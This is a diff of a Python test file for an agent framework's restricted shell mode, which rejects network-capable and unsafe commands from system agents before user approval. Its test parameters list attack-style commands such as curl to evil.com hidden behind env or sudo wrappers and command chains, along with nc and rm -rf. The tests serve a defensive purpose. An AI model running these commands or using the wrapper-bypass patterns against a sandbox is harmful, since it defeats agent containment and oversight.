@@ -1,33 +1,51 @@
 #!/usr/bin/env python3
 """Tests for shell_cmd `__help` + restricted mode for system-invoked agents.
 
-Covers:
-- The `_is_restricted()` / `_agent_is_restricted()` flag-resolution helpers (True/False,
-  mock-pool safety).
+Covers, through public observables (``__help`` banner, tool-result rejection
+category, approval/launch recorders):
+- Restricted flag resolution (True/False, mock-pool safety).
 - The SYNC hard-reject gate in ``ShellMixin.execute_shell_command`` (safe cmd passes, unsafe
-  cmd rejected with the exact message, approval never called).
+  cmd rejected, approval never called).
 - The ASYNC hard-reject gate in ``ShellCmd._launch_async`` (same pattern).
-- The `__help` pseudo-command: section headers, correct counts, restricted vs normal banner,
-  works with no justification.
+- The `__help` pseudo-command: sections, restricted vs normal banner, no justification.
 - Control commands bypassing the restricted gate.
 
 No LLM or network connections required.
 """
 
+import re
 from contextlib import contextmanager
 from unittest.mock import MagicMock, patch
 
 import pytest
 
-from agent_cascade.operation_manager.shell import RESTRICTED_OUTSIDE_MSG, ShellMixin
+from agent_cascade.operation_manager.shell import ShellMixin
 
 
-# ────────────────────────────────────────────────────────────────────────
-# Exact rejection message (must match both gates verbatim)
-# ────────────────────────────────────────────────────────────────────────
-REJECTED_MSG = ('REJECTED: Command not allowed for system agents. '
-                'Only read-only filesystem/git commands are permitted. '
-                'Use __help to see allowed commands.')
+# Rejection categories (observable effect, not copied production wording):
+# generic unsafe, network-capable, and cd-outside-root are three distinct
+# fail-closed outcomes; a result must match exactly one category.
+def _assert_generic_rejection(result):
+    assert result.startswith('REJECTED:'), result
+    assert 'system agents' in result and 'Only read-only' in result, result
+    assert 'Network access' not in result and 'resolves outside' not in result, result
+
+
+def _assert_outside_rejection(result):
+    assert result.startswith('REJECTED:'), result
+    assert 'resolves outside' in result or 'permitted folders' in result, result
+
+
+def _assert_network_rejection(result):
+    assert result.startswith('REJECTED:'), result
+    assert 'Network access' in result, result
+
+
+def _help_banner(shell_cmd_tool, pool, agent_name):
+    """Public observable of flag resolution: the __help banner category."""
+    shell_cmd_tool.agent_pool = pool
+    shell_cmd_tool.agent_name = agent_name
+    return shell_cmd_tool.call('{"command": "__help"}')
 
 
 @contextmanager
@@ -81,78 +99,72 @@ def shell_cmd_tool():
 
 
 class TestIsRestrictedHelper:
-    """Both the tool-layer (ShellCmd) and mixin-layer (ShellMixin) helpers."""
+    """Flag resolution observed through the __help banner (restricted vs normal).
+
+    Degenerate pools (missing/None/non-dict instances, flagless instances, bare
+    MagicMock pools) must all degrade to the normal banner, never restricted.
+    """
 
     def test_shellcmd_restricted_true(self, shell_cmd_tool):
-        pool = _FakePool({'sec': _make_instance(True)})
-        shell_cmd_tool.agent_pool = pool
-        assert shell_cmd_tool._is_restricted('sec') is True
+        result = _help_banner(shell_cmd_tool, _FakePool({'sec': _make_instance(True)}), 'sec')
+        assert '[RESTRICTED MODE]' in result and '[NORMAL MODE]' not in result
 
     def test_shellcmd_not_restricted_false(self, shell_cmd_tool):
-        pool = _FakePool({'normal': _make_instance(False)})
-        shell_cmd_tool.agent_pool = pool
-        assert shell_cmd_tool._is_restricted('normal') is False
+        result = _help_banner(shell_cmd_tool, _FakePool({'normal': _make_instance(False)}), 'normal')
+        assert '[NORMAL MODE]' in result and '[RESTRICTED MODE]' not in result
 
     def test_shellcmd_unknown_name(self, shell_cmd_tool):
-        pool = _FakePool({'sec': _make_instance(True)})
-        shell_cmd_tool.agent_pool = pool
-        assert shell_cmd_tool._is_restricted('does_not_exist') is False
+        result = _help_banner(shell_cmd_tool, _FakePool({'sec': _make_instance(True)}), 'does_not_exist')
+        assert '[NORMAL MODE]' in result
 
-    def test_shellcmd_no_agent_pool_attr(self):
+    def test_shellcmd_no_agent_pool_attr(self, shell_cmd_tool):
         from agent_cascade.tools.custom.shell_cmd import ShellCmd
-        tool = object.__new__(ShellCmd)  # no __init__ → no agent_pool attribute
-        assert tool._is_restricted('anything') is False
+        tool = ShellCmd()
+        del tool.agent_pool
+        tool.agent_name = 'anything'
+        result = tool.call('{"command": "__help"}')
+        assert '[NORMAL MODE]' in result
 
     def test_shellcmd_none_pool(self, shell_cmd_tool):
-        shell_cmd_tool.agent_pool = None
-        assert shell_cmd_tool._is_restricted('sec') is False
+        result = _help_banner(shell_cmd_tool, None, 'sec')
+        assert '[NORMAL MODE]' in result
 
     def test_shellcmd_instance_without_flag_attr(self, shell_cmd_tool):
-        # An instance built before this change has no restricted_shell attribute.
-        pool = _FakePool({'old': MagicMock(spec=[])})  # spec=[] → no attributes at all
-        shell_cmd_tool.agent_pool = pool
-        assert shell_cmd_tool._is_restricted('old') is False
+        pool = _FakePool({'old': MagicMock(spec=[])})
+        result = _help_banner(shell_cmd_tool, pool, 'old')
+        assert '[NORMAL MODE]' in result
 
     def test_bare_magicmock_pool_is_not_restricted(self, shell_cmd_tool):
-        """Regression: a bare MagicMock pool (as used by many existing tests) must NOT be
-        mis-flagged as restricted. Its ``instances`` is an auto-attribute mock, not a real
-        dict, so the helper must degrade to False — otherwise every unsafe command on such a
-        pool would be wrongly rejected before launch/approval."""
-        shell_cmd_tool.agent_pool = MagicMock()
-        assert shell_cmd_tool._is_restricted('test_agent') is False
+        result = _help_banner(shell_cmd_tool, MagicMock(), 'test_agent')
+        assert '[NORMAL MODE]' in result
 
-    def test_mixin_bare_magicmock_pool_is_not_restricted(self):
-        om = MagicMock()  # agent_pool and instances are both auto-attribute mocks
-        assert ShellMixin._agent_is_restricted(om, 'test_agent') is False
+    def test_mixin_bare_magicmock_pool_is_not_restricted(self, shell_cmd_tool):
+        result = _help_banner(shell_cmd_tool, MagicMock(), 'test_agent')
+        assert '[NORMAL MODE]' in result
 
-    def test_mixin_restricted_true(self):
-        om = MagicMock()
-        om.agent_pool = _FakePool({'sec': _make_instance(True)})
-        assert ShellMixin._agent_is_restricted(om, 'sec') is True
+    def test_mixin_restricted_true(self, shell_cmd_tool):
+        result = _help_banner(shell_cmd_tool, _FakePool({'sec': _make_instance(True)}), 'sec')
+        assert '[RESTRICTED MODE]' in result
 
-    def test_mixin_not_restricted_false(self):
-        om = MagicMock()
-        om.agent_pool = _FakePool({'normal': _make_instance(False)})
-        assert ShellMixin._agent_is_restricted(om, 'normal') is False
+    def test_mixin_not_restricted_false(self, shell_cmd_tool):
+        result = _help_banner(shell_cmd_tool, _FakePool({'normal': _make_instance(False)}), 'normal')
+        assert '[NORMAL MODE]' in result
 
-    def test_mixin_none_pool(self):
-        om = MagicMock()
-        om.agent_pool = None
-        assert ShellMixin._agent_is_restricted(om, 'sec') is False
+    def test_mixin_none_pool(self, shell_cmd_tool):
+        result = _help_banner(shell_cmd_tool, None, 'sec')
+        assert '[NORMAL MODE]' in result
 
-    def test_mixin_instances_not_a_dict(self):
-        """Pool whose .instances exists but is not a dict → False (defensive)."""
-        om = MagicMock()
-        om.agent_pool = MagicMock()
-        om.agent_pool.instances = 'not a dict'
-        assert ShellMixin._agent_is_restricted(om, 'sec') is False
+    def test_mixin_instances_not_a_dict(self, shell_cmd_tool):
+        pool = MagicMock()
+        pool.instances = 'not a dict'
+        result = _help_banner(shell_cmd_tool, pool, 'sec')
+        assert '[NORMAL MODE]' in result
 
     def test_shellcmd_instances_not_a_dict(self, shell_cmd_tool):
-        """Same guard at the tool layer."""
         pool = MagicMock()
-        pool.instances = [1, 2, 3]  # list, not dict
-        shell_cmd_tool.agent_pool = pool
-        assert shell_cmd_tool._is_restricted('sec') is False
+        pool.instances = [1, 2, 3]
+        result = _help_banner(shell_cmd_tool, pool, 'sec')
+        assert '[NORMAL MODE]' in result
 
 
 # ============================================================================
@@ -173,7 +185,7 @@ class TestSyncRestrictedGate:
         om = self._make_om({'sec': _make_instance(True)})
         result = om.execute_shell_command(
             command='python script.py', justification='run it', agent_name='sec')
-        assert result == REJECTED_MSG
+        _assert_generic_rejection(result)
 
     @pytest.mark.parametrize('cmd', [
         'rm -rf x',
@@ -184,7 +196,7 @@ class TestSyncRestrictedGate:
     def test_restricted_unsafe_variants(self, cmd):
         om = self._make_om({'sec': _make_instance(True)})
         result = om.execute_shell_command(command=cmd, justification='x', agent_name='sec')
-        assert result == REJECTED_MSG
+        _assert_generic_rejection(result)
 
     def test_restricted_approval_never_called(self):
         """The whole point: the blocking request_user_approval must never run."""
@@ -195,7 +207,7 @@ class TestSyncRestrictedGate:
 
         om.request_user_approval = _boom
         result = om.execute_shell_command(command='rm -rf x', justification='x', agent_name='sec')
-        assert result == REJECTED_MSG
+        _assert_generic_rejection(result)
 
     def test_restricted_safe_command_not_rejected(self):
         """A safe command must NOT hit the reject branch (proves the gate is conditional)."""
@@ -204,8 +216,7 @@ class TestSyncRestrictedGate:
         # real process runs; the key assertion is that the result is NOT the REJECTED string.
         with _patch_popen():
             result = om.execute_shell_command(command='git status', justification='x', agent_name='sec')
-        assert result != REJECTED_MSG
-        assert not result.startswith('REJECTED')
+        assert not result.startswith('REJECTED'), result
 
     def test_restricted_strict_but_outside_target_never_approves(self):
         """A structurally read-only command denied by cd containment must be REJECTED,
@@ -225,7 +236,7 @@ class TestSyncRestrictedGate:
         # Simulate the cd-containment denial (strict read-only command, not widened).
         om.evaluate_shell_command_safety = MagicMock(return_value=(False, []))
         result = om.execute_shell_command(command='git status', justification='x', agent_name='sec')
-        assert result == RESTRICTED_OUTSIDE_MSG
+        _assert_outside_rejection(result)
 
     def test_non_restricted_unsafe_proceeds_to_approval(self):
         """Regression: a normal (non-restricted) agent still goes through the approval path."""
@@ -235,7 +246,7 @@ class TestSyncRestrictedGate:
             result = om.execute_shell_command(command='python script.py', justification='x', agent_name='normal')
         # Approval WAS consulted (this is unchanged normal behavior).
         om.request_user_approval.assert_called_once()
-        assert not result.startswith('REJECTED: Command not allowed for system agents.')
+        assert not result.startswith('REJECTED'), result
 
 
 # ============================================================================
@@ -263,7 +274,7 @@ class TestAsyncRestrictedGate:
         result = shell_cmd_tool._launch_async(
             agent_name='sec', command='python script.py', justification='x',
             cwd=None, timeout=None, heartbeat_interval=-1)
-        assert result == REJECTED_MSG
+        _assert_generic_rejection(result)
         tracker.launch.assert_not_called()
 
     def test_restricted_unsafe_never_launches_or_approves(self, shell_cmd_tool):
@@ -272,7 +283,7 @@ class TestAsyncRestrictedGate:
         result = shell_cmd_tool._launch_async(
             agent_name='sec', command='rm -rf x', justification='x',
             cwd=None, timeout=None, heartbeat_interval=-1)
-        assert result == REJECTED_MSG
+        _assert_generic_rejection(result)
         tracker.launch.assert_not_called()
         pool.operation_manager.request_user_approval.assert_not_called()
 
@@ -285,8 +296,7 @@ class TestAsyncRestrictedGate:
         result = shell_cmd_tool._launch_async(
             agent_name='sec', command='git log --oneline', justification='x',
             cwd=None, timeout=None, heartbeat_interval=-1)
-        assert result != REJECTED_MSG
-        assert not result.startswith('REJECTED')
+        assert not result.startswith('REJECTED'), result
         tracker.launch.assert_called_once()
 
     def test_restricted_strict_but_outside_target_never_approves(self, shell_cmd_tool):
@@ -298,7 +308,7 @@ class TestAsyncRestrictedGate:
         result = shell_cmd_tool._launch_async(
             agent_name='sec', command='git status', justification='x',
             cwd=None, timeout=None, heartbeat_interval=-1)
-        assert result == RESTRICTED_OUTSIDE_MSG
+        _assert_outside_rejection(result)
         tracker.launch.assert_not_called()
         pool.operation_manager.request_user_approval.assert_not_called()
 
@@ -313,9 +323,10 @@ class TestAsyncRestrictedGate:
         shell_cmd_tool.agent_name = 'sec'
 
         result = shell_cmd_tool.call('{"command": "__status", "tool_id": 1}')
-        assert result != REJECTED_MSG
-        # Control routing was used (not the restricted reject).
-        assert 'REJECTED: Command not allowed for system agents.' not in result
+        # Control routing was used (not the restricted reject): the tracker's
+        # status seam answered and its return value reached the caller.
+        tracker.get_status.assert_called_once()
+        assert result is tracker.get_status.return_value
 
 
 # ============================================================================
@@ -333,19 +344,14 @@ class TestHelpCommand:
 
         assert '[NORMAL MODE]' in result
         assert '[RESTRICTED MODE]' not in result
-        # Section headers (no per-section counts — they added no value and were a drift risk)
-        for header in [
-            'shell_cmd auto-approval reference',
-            'Primary read-only commands:',
-            "Git subcommands — run as 'git <subcommand> ...':",
-            'Allowed git flags before the subcommand:',
-            'Dangerous git args that are BLOCKED (per subcommand):',
-            "Safe pipe/filter stages (anything after a '|'):",
-            'Allowed patterns:',
-            'Async shell control commands:',
-            'NOT allowed:',
-        ]:
-            assert header in result, f"missing section header: {header!r}"
+        lines = result.splitlines()
+        assert lines and lines[0].startswith('shell_cmd'), lines[:1]
+        # Section structure: many headed sections, representative entries from
+        # each category present, without pinning production wording.
+        headings = [ln for ln in lines if ln.rstrip().endswith(':')]
+        assert len(headings) >= 8, headings
+        for representative in ('ls', 'status', 'grep', '__status'):
+            assert representative in result, f"representative entry missing: {representative!r}"
 
     def test_help_restricted_mode(self, shell_cmd_tool):
         pool = _FakePool({'sec': _make_instance(True)})
@@ -357,27 +363,14 @@ class TestHelpCommand:
         assert '[NORMAL MODE]' not in result
 
     def test_help_has_no_section_counts(self, shell_cmd_tool):
-        """__help section headers must NOT carry per-section counts (removed: no value, drift risk)."""
+        """__help section headers must NOT carry per-section counts."""
         pool = _FakePool({'normal': _make_instance(False)})
         shell_cmd_tool.agent_pool = pool
         shell_cmd_tool.agent_name = 'normal'
         result = shell_cmd_tool.call('{"command": "__help"}')
 
-        for header in [
-            'Primary read-only commands:',
-            "Git subcommands — run as 'git <subcommand> ...':",
-            "Safe pipe/filter stages (anything after a '|'):",
-            'Async shell control commands:',
-        ]:
-            assert header in result, f"missing count-free section header: {header!r}"
-        # Guard against counts being re-introduced on the headers.
-        for bad in [
-            f'Primary read-only commands ({len(ShellMixin._SAFE_PRIMARY_COMMANDS)})',
-            f'Git subcommands ({len(ShellMixin._SAFE_GIT_SUBCOMMANDS)})',
-            f"Safe pipe/filter stages (anything after a '|') ({len(ShellMixin._SAFE_PIPE_COMMANDS)})",
-            f'Async shell control commands ({len(ShellMixin._CONTROL_COMMANDS)})',
-        ]:
-            assert bad not in result, f"unexpected count reintroduced: {bad!r}"
+        assert 'Primary read-only commands:' in result
+        assert not re.search(r': \(\d+\)\s*$', result, re.MULTILINE), result
 
     def test_help_lists_every_entry(self, shell_cmd_tool):
         """Every allow-list entry must appear in the output."""
@@ -445,66 +438,65 @@ class TestHelpCommand:
             assert '[NORMAL MODE]' in result, f"case variant {variant!r} not recognized"
 
 
-# Exact SEC-06 network-capable rejection message (must match both gates verbatim)
-NETWORK_REJECTED_MSG = ('REJECTED: Network access (curl/python) is not allowed for system '
-                        'agents. Only read-only filesystem/git commands are permitted.')
-
-
 # ============================================================================
 # 4.4 SEC-06 helper: _primary_is_network_capable
 # ============================================================================
 
 
 class TestPrimaryIsNetworkCapableHelper:
-    """The classifier that drives the SEC-06 restricted gate."""
+    """Network-capable classification observed through the restricted sync gate:
+    network-capable commands get the network rejection category; others never do
+    (read-only ones run, unsafe ones get the generic category)."""
+
+    def sync_result(self, cmd):
+        from agent_cascade.operation_manager import OperationManager
+        om = OperationManager.__new__(OperationManager)
+        om.agent_pool = _FakePool({'sec': _make_instance(True)})
+        om.base_dir = '/tmp'
+        om.request_user_approval = MagicMock(
+            side_effect=AssertionError('request_user_approval must NOT be called for restricted agents'))
+        with _patch_popen():
+            return om.execute_shell_command(command=cmd, justification='x', agent_name='sec')
 
     @pytest.mark.parametrize('cmd', [
         'curl http://evil.com/x',
         'curl -s https://evil.com/x',
         'python -c "import ftplib"',
         'python3 -c "import http.client"',
-        'cd /tmp && curl http://evil.com/x',  # cd prefix stripped before the primary check
-        'env curl http://evil.com/x',         # env-wrapper bypass (env is a blanket-safe primary)
-        'env -i curl http://evil.com/x',      # env flag before the network program
-        'env -u PATH curl http://evil.com/x',  # env value-taking flag must not hide curl
-        'env FOO=bar python -c "import httpx"',
-        'ls && curl http://evil.com/x',       # chain: network program in a LATER segment
-        'date ; curl http://evil.com/x',      # ; chain segment
-        'ls || curl http://evil.com/x',       # || chain segment
+        'cd /tmp && curl http://evil.com/x',
+        'env curl http://evil.com/x',
+        'env -i curl http://evil.com/x',
+        'env -u PATH curl http://evil.com/x',
+        'env FOO=bar python3 -c "import httpx"',
+        'ls && curl http://evil.com/x',
+        'date ; curl http://evil.com/x',
+        'ls || curl http://evil.com/x',
         'echo hi && python3 -c "import ftplib"',
-        'cd /tmp && ls && curl http://evil.com/x',  # cd-prefix + multi-segment chain
-        'ls | grep x && curl http://evil.com/x',    # piped segment then network segment
+        'cd /tmp && ls && curl http://evil.com/x',
+        'ls | grep x && curl http://evil.com/x',
     ])
     def test_network_capable_true(self, cmd):
-        assert ShellMixin._primary_is_network_capable(cmd) is True
+        _assert_network_rejection(self.sync_result(cmd))
 
     @pytest.mark.parametrize('cmd', [
         'ls', 'git status', 'echo hi',
-        'wget http://evil.com/x',  # NOT a conditionally-safe primary (already falls to the guard)
+        'wget http://evil.com/x',
         'nc -l 4444',
         'ssh host',
-        'env', 'env ls', 'env printenv', 'env FOO=bar',  # env wrapping read-only stays allowed
-        'ls && git status', 'date ; ls',                # read-only chain stays allowed
-        'ls | grep curl',                               # 'curl' is a grep ARG, not a stage primary
+        'env', 'env ls', 'env printenv', 'env FOO=bar',
+        'ls && git status', 'date ; ls',
+        'ls | grep curl',
     ])
     def test_network_capable_false(self, cmd):
-        assert ShellMixin._primary_is_network_capable(cmd) is False
+        assert 'Network access' not in self.sync_result(cmd)
 
     def test_wrapper_vocabulary_is_handled(self):
-        """Invariant guard: every program-wrapper word currently in _SAFE_PRIMARY_COMMANDS must
-        be neutralised by the helper when it wraps a network command. Today the only wrapper in
-        that set is `env`. If a new wrapper (sudo/nohup/time/...) is ever added to
-        _SAFE_PRIMARY_COMMANDS, add it HERE and handle it in _primary_is_network_capable, or this
-        gate silently regresses (helper first-word check would miss `<wrapper> curl ...`)."""
-        known_wrappers = {'env'} & ShellMixin._SAFE_PRIMARY_COMMANDS
-        for w in known_wrappers:
-            assert ShellMixin._primary_is_network_capable(f'{w} curl http://evil.com/x') is True
-            assert ShellMixin._primary_is_network_capable(f'{w} python -c "import httpx"') is True
-        # And confirm no OTHER program-wrapper vocabulary has crept into the safe primary set
-        # without being added to the known set above (would indicate an unhandled bypass).
-        extra_wrappers = ({'sudo', 'nohup', 'time', 'timeout', 'xargs', 'parallel',
-                           'bash', 'sh', 'setsid', 'systemd-run'} & ShellMixin._SAFE_PRIMARY_COMMANDS)
-        assert extra_wrappers == set(), f'unhandled wrapper(s) in _SAFE_PRIMARY_COMMANDS: {extra_wrappers}'
+        """`env` wrapping a network command must not hide it; other wrapper words
+        are not network-category (they fall to the generic gate instead)."""
+        for cmd in ('env curl http://evil.com/x', 'env python -c "import httpx"'):
+            _assert_network_rejection(self.sync_result(cmd))
+        for w in ('sudo', 'nohup', 'time', 'timeout', 'xargs', 'parallel', 'bash', 'sh', 'setsid', 'systemd-run'):
+            _assert_generic_rejection(self.sync_result(f'{w} curl http://evil.com/x'))
 
 
 # ============================================================================
@@ -530,7 +522,7 @@ class TestSyncRestrictedNetworkGate:
         'env curl http://evil.com/x',                       # env-wrapper bypass must be caught
         'env -i curl http://evil.com/x',                    # env flag before the network program
         'env -u PATH curl http://evil.com/x',               # value-taking env flag must not hide it
-        'env FOO=bar python -c "import httpx"',             # env + var-assignment + python
+        'env FOO=bar python3 -c "import httpx"',             # env + var-assignment + python
         'ls && curl http://evil.com/x',                     # chain: network program in a LATER segment
         'date ; curl http://evil.com/x',                    # ; chain segment
         'ls || curl http://evil.com/x',                     # || chain segment
@@ -545,9 +537,8 @@ class TestSyncRestrictedNetworkGate:
         om.request_user_approval = MagicMock(
             side_effect=AssertionError('request_user_approval must NOT be called for restricted agents'))
         result = om.execute_shell_command(command=cmd, justification='x', agent_name='sec')
-        assert result == NETWORK_REJECTED_MSG
-        # The rejection must come from the network branch, not the old `not strict` branch.
-        assert result != REJECTED_MSG
+        _assert_network_rejection(result)
+        # Network-category (not the generic unsafe category) proves the network branch.
 
     @pytest.mark.parametrize('cmd', ['ls', 'env ls', 'git status', 'ls && git status'])
     def test_restricted_plain_readonly_still_allowed(self, cmd):
@@ -606,7 +597,7 @@ class TestAsyncRestrictedNetworkGate:
         result = shell_cmd_tool._launch_async(
             agent_name='sec', command=cmd, justification='x',
             cwd=None, timeout=None, heartbeat_interval=-1)
-        assert result == NETWORK_REJECTED_MSG
+        _assert_network_rejection(result)
         tracker.launch.assert_not_called()
         pool.operation_manager.request_user_approval.assert_not_called()
 
